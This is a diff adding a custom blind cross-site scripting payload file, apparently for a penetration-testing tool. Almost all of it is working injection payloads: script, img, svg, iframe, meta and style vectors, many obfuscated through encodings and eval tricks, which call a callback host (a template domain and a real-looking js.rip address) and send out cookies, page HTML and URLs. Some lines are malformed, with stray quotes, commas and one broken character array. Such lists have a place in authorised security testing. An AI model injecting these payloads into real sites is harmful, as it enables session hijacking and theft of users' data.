@@ -1,0 +1,60 @@
+# Custom Blind XSS Payloads
+# Use with: --payloads-file custom_payloads.txt
+#
+# Variables available:
+#   {callback_domain} - Your callback domain
+#   {uuid} - Unique identifier for this payload
+#
+# Example payloads (add your own below):
+
+# Basic vectors
+<script>fetch('//{callback_domain}/?id={uuid}')</script>
+<img src=x onerror=fetch`//{callback_domain}/?id={uuid}`>
+<svg/onload=fetch`//{callback_domain}/?id={uuid}`>
+
+# With data exfiltration
+<script>fetch('//{callback_domain}/?id={uuid}&data='+btoa(document.cookie))</script>
+<img src=x onerror=fetch`//{callback_domain}/?id={uuid}&loc=${btoa(location.href)}`>
+
+# Context-specific
+';fetch('//{callback_domain}/?id={uuid}');//
+";fetch('//{callback_domain}/?id={uuid}');//
+</script><script>fetch('//{callback_domain}/?id={uuid}')</script>
+
+# Add your custom payloads below:
+
+"<script>fetch`https://js.rip/omfoo/?id={uuid}&c=${btoa(document.cookie)}`</script>",
+"<img src=x onerror=fetch`https://js.rip/omfoo/?id={uuid}&d=${btoa(document.body.innerHTML)}`>",
+"<body onbeforeunload=navigator.sendBeacon('https://js.rip/omfoo/?id={uuid}',btoa(document.documentElement.outerHTML))>",
+"<svg/onload=fetch`https://js.rip/omfoo/?id={uuid}`>",
+"<script type=module>import('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>\\x66\\x65\\x74\\x63\\x68('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>self['\\146\\145\\164\\143\\150']('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window['\\u0066\\u0065\\u0074\\u0063\\u0068']('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window['fe'+'tc'+'h']('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window[('fe'+'tch')]('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window[/fe/.source + /tch/.source]('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window[/f/.source+/e/.source+/t/.source+/c/.source+/h/.source]('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>self[8680439..toString(36)](`https://js.rip/omfoo/?id={uuid}`)</script>",
+"<script>self[(36).toString(36)+(101).toString(36)+(116).toString(36)+(99).toString(36)+(104).toString(36)](`https://js.rip/omfoo/?id={uuid}`)</script>",
+"<script>eval(String.fromCharCode(102,101,116,99,104,40,39,47,47) + 'js.rip/omfoo' + String.fromCharCode(47,63,105,100,61) + '{uuid}' + String.fromCharCode(39,41))</script>",
+"<script>eval(String.fromCharCode(...[102,101,116,99,104,40,39,47,47,js.rip/omfoo,47,63,105,100,61,{uuid},39,41]))</script>",
+"<script>eval(atob('ZmV0Y2goJy8ve2NhbGxiYWNrX2RvbWFpbn0vP2lkPXt1dWlkfScp'))</script>",
+"<script>eval('hcetf'.split('').reverse().join('') + '(`https://js.rip/omfoo/?id={uuid}`)')</script>",
+"<script>eval(atob(btoa('fetch(`https://js.rip/omfoo/?id={uuid}`)'.split('').reverse().join(''))))</script>",
+"<script>eval(eval('\\'x66\\'x65\\'x74\\'x63\\'x68(\\x27https://js.rip/omfoo/?id={uuid}\\x27)'))</script>",
+"<script>eval(`eva${'l'}(${atob('ZmV0Y2goJy8ve2NhbGxiYWNrX2RvbWFpbn0vP2lkPXt1dWlkfScp')})`)</script>",
+"<script>window['\\u{66}\\u{65}\\u{74}\\u{63}\\u{68}']('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>window['f\\145t\\143h']('https://js.rip/omfoo/?id={uuid}')</script>",
+"<script>document.createElement('script').src='https://js.rip/omfoo/?id={uuid}'</script>",
+"<script>new Function('fetch(`https://js.rip/omfoo/?id={uuid}`)')()</script>",
+"';fetch('https://js.rip/omfoo/?id={uuid}');//",
+"\";fetch('https://js.rip/omfoo/?id={uuid}');//",
+"jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */onerror=fetch`https://js.rip/omfoo/?id={uuid}`)//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=fetch`https://js.rip/omfoo/?id={uuid}`//>",
+"<iframe srcdoc=\"&#60;script>fetch('https://js.rip/omfoo/?id={uuid}')&#60;/script>\"></iframe>",
+"<img src='https://js.rip/omfoo/?id={uuid}&exfil='+btoa(document.cookie)>",
+"<base href='https://js.rip/omfoo/'> <img src='/?id={uuid}'>",
+"<meta http-equiv='refresh' content='0;url=https://js.rip/omfoo/?id={uuid}'>",
+"<script>location='ja'+'vas'+'cript:fe'+'tch(`https://js.rip/omfoo/?id={uuid}`)'</script>",
+"<object data='https://js.rip/omfoo/?id={uuid}'>",
+"<style>@import 'https://js.rip/omfoo/?id={uuid}';</style>
